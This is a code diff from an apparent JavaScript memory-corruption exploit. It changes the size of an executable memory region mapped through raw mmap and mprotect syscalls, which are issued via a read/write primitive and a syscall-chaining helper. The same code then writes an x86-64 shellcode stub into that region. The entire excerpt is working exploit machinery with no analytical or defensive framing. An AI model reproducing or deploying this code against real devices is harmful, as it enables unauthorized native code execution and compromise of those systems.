@@ -862,17 +862,17 @@ function run(){
                   var PAY=0n;
                   try{
                     RW.write64(rig2.F,0n);
-                    wBuildCalls(rig2,[{num:477,args:[0n,0x200000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                    wBuildCalls(rig2,[{num:477,args:[0n,0x300000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                     await rig2.rpc("fire",s2Lo,s2Hi);
                     PAY=RW.read64(rig2.F);
                     if(!(PAY>0x10000n && PAY<0x800000000000n)){
                       RW.write64(rig2.F,0n);
-                      wBuildCalls(rig2,[{num:477,args:[0n,0x200000n,3n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      wBuildCalls(rig2,[{num:477,args:[0n,0x300000n,3n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                       await rig2.rpc("fire",s2Lo,s2Hi);
                       PAY=RW.read64(rig2.F);
                       if(PAY>0x10000n && PAY<0x800000000000n){
                         RW.write64(rig2.F,0n);
-                        wBuildCalls(rig2,[{num:74,args:[PAY,0x200000n,7n,0n,0n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                        wBuildCalls(rig2,[{num:74,args:[PAY,0x300000n,7n,0n,0n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                         await rig2.rpc("fire",s2Lo,s2Hi);
                       } else { PAY=0n; }
                     }
@@ -1465,7 +1465,7 @@ function run(){
                                           ;
                                           if(maxn===(newMax|0)){
                                             ;
-                                            qDoSys(74,PAY,0x200000n,7n,0n,0n);
+                                            qDoSys(74,PAY,0x300000n,7n,0n,0n);
                                             var mrv=RW.read64(SCR);
                                             ;
                                             if(mrv===0n){
@@ -1487,7 +1487,7 @@ function run(){
                                               }
                                               for(; cgi<gbk.length; cgi++) RW.view.setUint8(gpOff+cgi,gbk[cgi]);
                                               ;
-                                              var LOWP=PAY+0x240000n;
+                                              var LOWP=PAY+0x260000n;
                                               var lowOff=Number(LOWP-RW.base);
                                               var tstub=[0x48,0xb8,0x78,0x56,0x34,0x12,0x00,0x00,0x00,0x00,0x48,0xb9,0x90,0x6c,0x00,0x00,0x00,0x00,0x00,0x00,0x48,0x89,0x01,0x31,0xc0,0xc3];
                                               for(var ts=0; ts<tstub.length; ts++) RW.view.setUint8(lowOff+ts,tstub[ts]);
